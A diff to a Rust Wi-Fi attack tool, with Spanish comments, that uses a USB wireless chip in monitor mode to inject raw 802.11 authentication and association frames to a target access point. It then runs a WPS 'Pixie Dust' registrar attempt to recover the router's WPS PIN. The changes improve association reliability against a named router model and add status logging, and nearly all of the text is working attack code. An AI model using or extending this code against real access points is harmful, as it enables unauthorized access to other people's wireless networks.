@@ -3978,7 +3978,6 @@ fn main() {
         }
         use rand::RngCore;
         let mut rng = rand::thread_rng();
-        let mut rng = rand::thread_rng();
         let mut sta = STA_M;
         let Some((mon_vif, chip_mac)) = bring_up_mac(&h, &mut buf, VIF_MON, None, "MM_ADD_IF(mon_wpsreg)") else {
             println!("ERROR: no se pudo crear la vif monitor (WinUSB/driver)");
@@ -3989,7 +3988,11 @@ fn main() {
             sta = chip_mac;
         }
         let band: u8 = if freq > 3000 { 1 } else { 0 };
-        // RSN IE del AP (beacon/probe, 6 s)
+        // RSN del AP (solo diagnostico/log). El AssocReq usa SIEMPRE el RSN
+        // generico CCMP/PSK: medido 22/12 con sagemcomDEF0, el RSN real del
+        // beacon (24 B, pairwise CCMP+TKIP) en el AssocReq impedia la
+        // asociacion (0 AssocResp en 3 intentos), igual que en wps_probe
+        // (camino que asocia OTA: rsn=generica -> raw_assoc Some(0)).
         let mut rsn_ie: Option<Vec<u8>> = None;
         {
             let dl = Instant::now() + Duration::from_secs(6);
@@ -4008,7 +4011,8 @@ fn main() {
                 if rsn_ie.is_some() { break; }
             }
         }
-        println!("AIC_WPS_REG rsn={}", if rsn_ie.is_some() { "del AP" } else { "generica" });
+        println!("AIC_WPS_REG rsn={}{}", if rsn_ie.is_some() { "del AP" } else { "generica" },
+            rsn_ie.as_ref().map(|v| format!(" len={} hex={}", v.len(), v.iter().map(|b| format!("{b:02x}")).collect::<String>())).unwrap_or_default());
         let prime = dh_prime();
         let privk = loop {
             let mut rb = [0u8; 192];
@@ -4016,7 +4020,10 @@ fn main() {
             let v = num_bigint::BigUint::from_bytes_be(&rb);
             if v >= num_bigint::BigUint::from(2u32) && v < prime { break v; }
         };
-        // Canal en vif STA
+        // Canal en vif STA + monitor ANTES de asociar (mismo orden que el
+        // camino wps_probe que asocia OTA: MM_SET_CHANNEL -> IEs -> ME_MONITOR
+        // con auto_reply=1 -> raw Auth/Assoc). No se captura RSN tras fijar el
+        // canal: los 6 s de lectura tras ME_MONITOR se omiten a proposito.
         {
             let mut chp: Vec<u8> = vec![band, 0];
             chp.extend_from_slice(&freq.to_le_bytes());
@@ -4025,10 +4032,10 @@ fn main() {
             chp.push(20); chp.push(0); chp.push(0);
             let _ = send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &chp, MM_SET_CHANNEL_REQ + 1, 2000);
         }
-        // ie_buf: RSN + WPS IE (enrollee)
+        // ie_buf: RSN generico + WPS IE (enrollee)
         let generic_rsn: [u8; 20] = [0x01,0x00, 0x00,0x0f,0xac,0x04, 0x01,0x00, 0x00,0x0f,0xac,0x04,
                                      0x01,0x00, 0x00,0x0f,0xac,0x02, 0x00,0x00];
-        let rsn = rsn_ie.as_deref().unwrap_or(&generic_rsn);
+        let rsn = &generic_rsn;
         let mut ie_buf: Vec<u8> = Vec::new();
         ie_buf.push(48u8);
         ie_buf.push(rsn.len().min(255) as u8);
@@ -4040,24 +4047,32 @@ fn main() {
         ie_buf.resize(256, 0);
         let wps_ie_use: Vec<u8> = wps_ie.clone();
         let assoc_ie_link: Vec<u8> = wps_ie_use.clone();
+        let mon_ok = set_monitor_channel(&h, &mut buf, freq);
+        println!("AIC_WPS_REG canal freq={freq} monitor={mon_ok}");
         // Raw auth/assoc (hasta 3 intentos)
         let mgmt_status = wps_tx_status(freq, false, true);
-        let mut assoc_ok = false;
-        for _assoc_try in 1..=3u8 {
+        let mut assoc_status_final: Option<u16> = None;
+        for assoc_try in 1..=3u8 {
             let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
             let auth_pkt = build_aic_data_packet(&auth, mon_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
             let _ = send_aic_data(&h, &auth_pkt, false);
             let dl_auth = Instant::now() + Duration::from_secs(2);
             let mut db = vec![0u8; RX_URB_BUF];
+            let mut auth_resp_n: u32 = 0;
+            let mut mgmt_to_us: u32 = 0;
             while Instant::now() < dl_auth {
                 let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
-                let _ = rx_frames(&db, n).count();
+                for (rf, _) in rx_frames(&db, n) {
+                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && rf.a1 == sta { mgmt_to_us += 1; if st == 11 { auth_resp_n += 1; } }
+                }
             }
-            // AssocReq
-            let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, rsn_ie.as_deref(), &wps_ie_use);
+            // AssocReq con RSN generico (nunca el real del AP: ver nota arriba)
+            let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, None, &wps_ie_use);
             let assoc_pkt = build_aic_data_packet(&assoc_req, mon_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
             let _ = send_aic_data(&h, &assoc_pkt, false);
-            assoc_ok = false;
+            let mut assoc_ok = false;
+            let mut try_status: Option<u16> = None;
             let dl_assoc = Instant::now() + Duration::from_secs(5);
             while Instant::now() < dl_assoc {
                 let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
@@ -4067,12 +4082,22 @@ fn main() {
                         let fixed = 24usize;
                         if f.len() >= fixed + 4 {
                             let code = u16::from_le_bytes([f[fixed+2], f[fixed+3]]);
+                            try_status = Some(code);
                             if code == 0 { assoc_ok = true; }
-                        } else { assoc_ok = true; }
+                        } else {
+                            assoc_ok = true;
+                            try_status = Some(0);
+                        }
                     }
                 }
             }
-            println!("AIC_WPS_REG raw_assoc assoc_ok={}", assoc_ok);
+            if assoc_ok {
+                assoc_status_final = Some(0);
+            } else if try_status.is_some() {
+                assoc_status_final = try_status;
+            }
+            println!("AIC_WPS_REG raw_assoc try={} rsn=generico assoc_ok={} status={:?} auth_resp={} mgmt_to_us={}",
+                assoc_try, assoc_ok, try_status, auth_resp_n, mgmt_to_us);
             if assoc_ok { break; }
             std::thread::sleep(Duration::from_millis(300));
         }
@@ -4104,7 +4129,7 @@ fn main() {
             bssid,
             sta,
             ssid: ssid_bytes.clone(),
-            rsn_ie,
+            rsn_ie: None,
             freq,
             stale: false,
             assocspoof: false,
@@ -4113,8 +4138,9 @@ fn main() {
             assoc_ie: assoc_ie_link,
             privk,
         };
-        println!("AIC_WPS_REG start bssid={} freq={} sta={} pixie=1", mac_str(&bssid), freq, mac_str(&chip_mac));
-        let rep = wps_registrar_attempt(&h, &link, &pin, Duration::from_millis(step_timeout_ms));
+        println!("AIC_WPS_REG start bssid={} freq={} sta={} pixie=1", mac_str(&bssid), freq, mac_str(&sta));
+        let mut rep = wps_registrar_attempt(&h, &link, &pin, Duration::from_millis(step_timeout_ms));
+        rep.assoc_status = assoc_status_final;
         let pixie_pin = if rep.pixie_ok {
             rep.pin.map(|p| String::from_utf8_lossy(&p[..]).into_owned()).unwrap_or_else(|| "none".to_string())
         } else {
